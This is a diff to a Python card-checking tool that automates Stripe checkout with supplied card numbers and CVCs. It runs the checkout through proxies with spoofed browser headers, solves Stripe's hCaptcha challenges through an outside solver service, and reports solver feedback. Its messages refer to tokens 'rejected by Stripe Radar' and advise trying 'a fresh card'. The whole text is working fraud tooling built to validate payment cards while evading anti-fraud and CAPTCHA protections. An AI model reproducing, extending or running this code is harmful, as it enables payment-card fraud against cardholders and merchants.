@@ -483,17 +483,19 @@ def build_verify_challenge_form(
     challenge_token: str,
     challenge_ekey: str | None = None,
 ) -> dict[str, str]:
-    """Stripe ``intent_confirmation_challenge`` verify_challenge body."""
-    pdata = {
-        "client_secret": client_secret,
+    """Stripe ``intent_confirmation_challenge`` verify_challenge body.
+
+    Field order + empty ``challenge_response_ekey`` match the browser capture:
+    ``challenge_response_token`` → ``challenge_response_ekey`` → ``client_secret`` → …
+    """
+    return {
         "challenge_response_token": challenge_token,
+        "challenge_response_ekey": challenge_ekey or "",
+        "client_secret": client_secret,
         "captcha_vendor_name": "hcaptcha",
         "key": pk,
         "_stripe_version": _api_version(),
     }
-    if challenge_ekey:
-        pdata["challenge_response_ekey"] = challenge_ekey
-    return pdata
 
 
 async def _verify_pi_challenge(
@@ -655,6 +657,7 @@ async def check_card_checkout(
 
         outcome, message = resolve_payment_intent_outcome(pi)
         verified_challenge = False
+        challenge_solve_id: str | None = None
         if outcome == "challenge" and nonecap.solve_enabled():
             ch_sitekey, ch_rqdata, _ = _intent_challenge_context(pi)
             sitekey, init_rqdata = extract_passive_captcha(init_body)
@@ -668,6 +671,8 @@ async def check_card_checkout(
                     proxy_session=proxy_session,
                     user_agent=stripe_ua,
                 )
+                if isinstance(solve.get("id"), str):
+                    challenge_solve_id = solve["id"]
                 token = solve.get("token")
                 if isinstance(token, str) and token.strip():
                     challenge_token = token.strip()
@@ -694,6 +699,10 @@ async def check_card_checkout(
                     "(NoneCap could not run)."
                 )
 
+        # The verify_challenge response is terminal (browser flow: confirm →
+        # verify_challenge → resolved PI). Do NOT re-confirm — a second confirm
+        # submits the card again and Stripe issues a fresh challenge, clobbering
+        # the real result. Only poll payment_pages if verify left it unresolved.
         if verified_challenge and outcome == "challenge":
             try:
                 page_body = await _retrieve_payment_page(
@@ -709,53 +718,10 @@ async def check_card_checkout(
             except ValueError:
                 pass
 
-        if outcome == "challenge" and verified_challenge:
-            # Re-confirm after verify (browser flow); passive token is P0 from init, not P1 challenge.
-            confirm_pdata = _encode_form(
-                _confirm_fields(
-                    pk=pk,
-                    cs_id=cs_id,
-                    stripe_js_id=stripe_js_id,
-                    init_body=init_body,
-                    guid=guid,
-                    muid=muid,
-                    sid=sid,
-                    identity=identity,
-                    billing=billing,
-                    number=number,
-                    month=month,
-                    year=year,
-                    cvc=cvc,
-                    passive_captcha_token=passive_token,
-                )
-            )
-            confirm_res = await http.post(
-                confirm_url,
-                pdata=confirm_pdata,
-                headers=_stripe_js_headers(stripe_ua),
-                session=proxy_session,
-            )
-            raise_for_stripe_response(confirm_res, "Checkout confirm (after captcha)")
-            confirm_body = confirm_res.json()
-            if isinstance(confirm_body, dict):
-                if confirm_body.get("error"):
-                    err = confirm_body["error"]
-                    if isinstance(err, dict) and err.get("code") in {"incorrect_cvc", "invalid_cvc"}:
-                        proxy_ip = await _proxy_exit_ip(session) if http.proxy_enabled() else None
-                        return _ccn_result(
-                            message=str(err.get("message") or err.get("code")),
-                            brand=None,
-                            country=None,
-                            client_ip=None,
-                            proxy_ip=proxy_ip,
-                            cvc_check=None,
-                            amount=display_amount,
-                            started=started,
-                        )
-                pi2 = _extract_payment_intent(confirm_body)
-                if pi2 is not None:
-                    pi = pi2
-                    outcome, message = resolve_payment_intent_outcome(pi)
+        # Report the challenge-token outcome to NoneCap (free; sharpens solves).
+        if challenge_solve_id:
+            accepted = outcome != "challenge"
+            await nonecap.report_feedback(challenge_solve_id, accepted=accepted)
 
         result = _checkout_result_from_pi(
             pi,
@@ -764,8 +730,16 @@ async def check_card_checkout(
             session=session,
         )
         if outcome == "challenge" and nonecap.solve_enabled() and "captcha challenge failed" not in message.lower():
-            result["message"] = (
-                f"{message} (NoneCap/verify did not clear the challenge — check sticky proxy + STRIPE_CHECKOUT_VIA_PROXY=1.)"
-            )
+            if verified_challenge:
+                result["message"] = (
+                    "hCaptcha token rejected by Stripe Radar — verify_challenge "
+                    "re-challenged instead of resolving. Token passed hCaptcha but "
+                    "Stripe did not accept it (card/IP risk). Retry or use a fresh card."
+                )
+            else:
+                result["message"] = (
+                    f"{message} (NoneCap/verify did not clear the challenge — "
+                    "check sticky proxy + STRIPE_CHECKOUT_VIA_PROXY=1.)"
+                )
         result["proxy_ip"] = await _proxy_exit_ip(session) if http.proxy_enabled() else None
         return result
